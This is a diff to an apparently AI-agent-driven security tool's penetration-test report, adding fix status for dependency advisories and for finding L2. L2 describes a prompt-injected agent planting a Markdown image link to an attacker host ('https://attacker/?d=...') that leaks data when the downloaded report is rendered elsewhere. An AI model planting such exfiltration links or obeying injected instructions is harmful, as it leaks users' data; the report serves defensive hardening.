@@ -8,7 +8,8 @@ Whole-application penetration test of 8Rack at `main` d7cc7ab (after PRs #34 and
 All tests ran on this machine against these services. Nothing was sent to third-party hosts. No tool run was approved through 8Rack: the tool-server tests called the server's own `run_command` inside the container with harmless arguments, and the requests went only to 8Rack's own loopback services.
 
 **Status:** H1 and H2 were fixed the same day on the branch `fix-scope-and-curl`, and M1 and M2 on
-`fix-m1-m2`. Each fix is described under its finding. The Low items are open in `TODO.md`.
+`fix-m1-m2`, and the Low items on `fix-low-findings`. Each fix is described under its finding. Only
+`pip-audit` on the Python servers is still open (`TODO.md`).
 
 ## Threat model
 
@@ -169,11 +170,21 @@ curl adds options every release, so a block list will keep missing new ones.
 
 **Fix:** run `npm audit fix` in both workspaces and re-run the tests. Upgrade Express so it picks up the fixed `body-parser`, `qs` and `proxy-addr`.
 
+**Status: fixed.**
+- `npm audit fix` cleared the backend completely.
+- The frontend's last two advisories were `@tailwindcss/typography` 0.5.20, which pins `postcss-selector-parser` 6.0.10. `--force` would have downgraded typography to 0.5.4. Instead, an npm `overrides` entry gives it 6.1.6, the same major version with the fix.
+- Both workspaces now report 0 vulnerabilities. The build still emits the `.prose` styles.
+
 #### L2: A downloaded report can make a request when it is rendered somewhere else
 
 - **Where:** `frontend/src/components/ReportsPanel.tsx` (Markdown download).
 - In the app, Markdown images become links (`Markdown.tsx#ImageAsLink`), so nothing loads by itself. The downloaded `.md` file keeps `![x](https://attacker/?d=...)` as is. When it is pasted into a bug-bounty platform or opened in a Markdown viewer, the image loads, and an injected agent chose that URL.
 - **Fix:** when the report's Markdown is built in `reportManager.ts`, rewrite image syntax in agent-written sections to a plain link.
+
+**Status: fixed.**
+- `reportEvidence.ts#neutralizeRemoteContent` runs over the whole assembled report.
+- Outside code, images become links and raw HTML tags are escaped. Finding titles and descriptions are covered too, not just the agent's sections.
+- Fenced and inline code, which holds the recorded evidence, stays exactly as it was.
 
 ### Info
 
